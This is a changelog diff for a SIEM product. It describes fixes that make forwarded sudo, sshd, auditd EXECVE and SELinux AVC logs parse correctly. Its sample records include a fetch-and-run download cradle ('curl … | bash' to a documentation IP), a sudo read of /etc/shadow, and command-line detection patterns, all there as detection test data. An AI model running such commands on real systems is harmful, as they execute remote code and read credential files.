@@ -3,6 +3,35 @@
 All notable changes to ExSIEM will be documented in this file.
 
 
+## [2.757.0] - 2026-08-03
+
+### Linux host telemetry broke the moment the host forwarded it
+
+Four defects that all worked when the file was read **locally** and failed **over syslog** — which is the normal enterprise deployment, so the gap was invisible to spot checks.
+
+**Sudo over syslog lost the invoking user AND the privileged command.** `parseSyslog3164` already hands auth daemons to `parseAuthLog` and returns a finished `syslog3164_auth` record. The dispatcher then threw it away: it re-parsed the inner message and preferred *any* result whose `parserUsed` was not `raw`/`syslog3164`. A sudo body is nothing but `k=v` pairs, so `kv-generic` always won:
+
+```
+local  {"p":"authlog","cat":"authentication","user":"alice","action":"sudo: /usr/bin/cat /etc/shadow"}
+<85>…  {"p":"kv-generic","cat":"general"}                       ← same event, forwarded
+```
+
+Every forwarded privilege escalation arrived as category `general` with `user` and `action` NULL, so `action~"sudo:"` rules and every privilege-escalation dashboard saw **zero** events from forwarded hosts while working perfectly on locally-read files. sshd survived — its message contains no `k=v` — which is exactly what hid the defect. Only a *generic* envelope may now be overridden by the inner re-parse.
+
+**RFC5424-forwarded auth was never normalized at all.** `parseSyslog5424` had no `AUTH_PROGRAM_RE` hand-off, and the dispatcher's inner re-parse cannot rescue it: the bare body `Failed password for root from 203.0.113.77 port 51515 ssh2` carries no syslog framing for `parseAuthLog`'s regex to anchor on, so it returns `raw` and the branch rejects it. RFC5424 is what rsyslog emits under `RSYSLOG_SyslogProtocol23Format` and what syslog-ng's `syslog()` driver emits — the standard for TLS/relay forwarding. On those hosts a **failed root login was field-identical to a successful publickey login**: same category `syslog`, same level `info`, `user` and `action` both NULL. Brute-force threshold rules, impossible-travel and first-time-root-login detections all saw nothing. The hand-off now mirrors the 3164 one, and the 5424 envelope timestamp stays authoritative — the reconstructed year-less stamp exists only to satisfy `parseAuthLog`'s regex and is never stored as the event time.
+
+**auditd EXECVE argv was parsed into a local map and emitted nowhere.** EXECVE is the record that carries the argv, and the executed command line is the single highest-value field in Linux process telemetry. Worse, the post-parse extractor's user-agent fallback matches any trailing quoted token containing `curl`/`wget`/`python`, so a download cradle landed in `fields.userAgent`:
+
+```
+{"p":"auditd","cat":"process","fields":{"userAgent":"curl -s http://198.51.100.9/x.sh | bash"}}
+```
+
+Doubly harmful — command-line rules (`fields.commandLine contains "| bash"`, LOLBin and download-cradle detections) found nothing, and the UA baselines UEBA builds were poisoned with shell commands. And an EXECVE whose last argument didn't happen to look like a user agent lost the argv entirely. argv is now reconstructed in index order with auditd's **hex encoding decoded** — auditd hex-encodes any argument containing a space or quote, which is precisely the shape an attacker's command line has — with PROCTITLE decoded as a fallback. Populating `fields` on the record also stops the extractor from running on the line at all, which is what caused the misfiling.
+
+**`parseAuditd` stole every SELinux AVC line.** Dispatch is source-ordered: `parseAuditd` is step 10 with the gate `/^type=\w+\s+msg=audit/`, and native `/var/log/audit/audit.log` AVC records start `type=AVC msg=audit(` — so `parseSELinuxAVC` at step 230 was **structurally unreachable for its primary source**. An AVC record has no `op=` and `isExec` is false, so `action` came out `undefined` and `action=deny` rules never matched an SELinux denial; a *granted* AVC was stamped `warn` identically to a denial; and `comm=` plus the `scontext`/`tcontext` pair — the two fields every AVC rule keys on — were dropped. The `node=`-prefixed variant (remote audispd forwarding) escaped the gate and reached the right parser, so the same event normalized two incompatible ways depending only on transport. `parseAuditd` now declines AVC verdict lines, and `parseSELinuxAVC` emits the security contexts, the object class, the target name, and whether the policy was actually **enforcing** (`permissive=1` means the denial was logged but allowed — the opposite operational meaning).
+
+**Verified:** `tsc --noEmit` clean · security-regression gate **1,722 passed / 0 failed** · parser-universe 22/22 with the ratchet holding at 2,378 · parser-corpus 2,767/0 · parser-completeness 195/195 · parser-health, parser-affinity, microsoft-parsers, count-consistency all green. New behavioural block **2r** pairs each forwarded form against its locally-read equivalent and guards that a `SYSCALL` record still routes to `auditd`; source invariant **#678** pins the dispatch gates and both hand-offs. 36 of the 58 findings in `docs/PARSER_AUDIT_FINDINGS.md` are now struck through.
+
 ## [2.756.0] - 2026-08-03
 
 ### Remote access and web proxy: the failed login and the blocked request both arrived unattributed
